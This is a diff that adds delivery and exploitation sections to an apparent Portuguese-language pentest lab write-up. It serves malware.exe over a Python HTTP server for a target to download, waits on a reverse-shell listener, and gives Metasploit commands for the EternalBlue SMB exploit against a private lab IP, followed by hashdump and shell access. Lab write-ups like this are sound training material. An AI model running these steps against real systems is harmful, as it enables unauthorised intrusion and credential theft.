@@ -104,5 +104,62 @@ set LPORT 666
 exploit
 ```
 
+# ENTREGA
+
+Uma das fases mais difíceis, onde o objetivo é disponibilizar o payload para o Alvo executar.
+
+Existem diferentes métodos de entrega, como:
+
+- Pendrive: utilização de mídia removível.
+- GoPhish: simulação de campanhas de phishing.
+- SEToolkit: simulação de técnicas de Engenharia Social.
+- Servidor HTTP: disponibilização do arquivo para download pela rede.
+
+Vamos usar um server HTTP para que o Alvo baixe o arquivo
+
+Abre o server HTTP
+```bash
+python3 -m http.server 80
+```
+
+![Entrega](evidence/e1.png)
+
+O comando inicia um servidor HTTP na porta 80, disponibilizando o arquivo `malware.exe` que esta no diretorio.
+
+![Entrega](evidence/e2.png)
+
+# EXPLORAÇÃO
+
+Executa o listener e espera o cliente executar o malware.exe para se conectar
+
+Reverseshell consegue navegador o ambiente, coletar informações etc
+
+Eternal Blue
+
+```bash
+search type:exploit eternal blue
+use exploit/windows/smb/ms17_010_eternalblue
+show options
+set RHOSTS 192.168.75.131
+exploit
+```
+
+Acesso com Sucesso.
+
+![Exp](evidence/ex1.png)
+
+Testando comandos na maquina alvo.
+
+![Exp](evidence/ex2.png)
+
+Explorando o Hashdump
+
+![Exp](evidence/ex3.png)
+
+Acesso o Shell
+
+![Exp](evidence/ex4.png)
+
+
 
 
